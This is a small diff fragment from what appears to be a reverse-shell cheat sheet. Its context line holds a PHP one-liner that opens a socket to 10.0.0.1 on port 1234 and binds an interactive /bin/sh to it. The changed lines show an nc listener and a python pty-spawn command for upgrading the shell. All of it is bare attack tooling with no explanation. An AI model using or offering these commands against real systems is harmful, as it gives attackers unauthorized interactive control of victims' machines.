@@ -24,8 +24,8 @@ php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 
 
 nc -lvnp ports
-c2
-python -c "import pty;pty.spawn(\"/bin/bash\")")
+`````c2 command`````
+`````python -c "import pty;pty.spawn(\"/bin/bash\")")`````
 
 control-Z
 
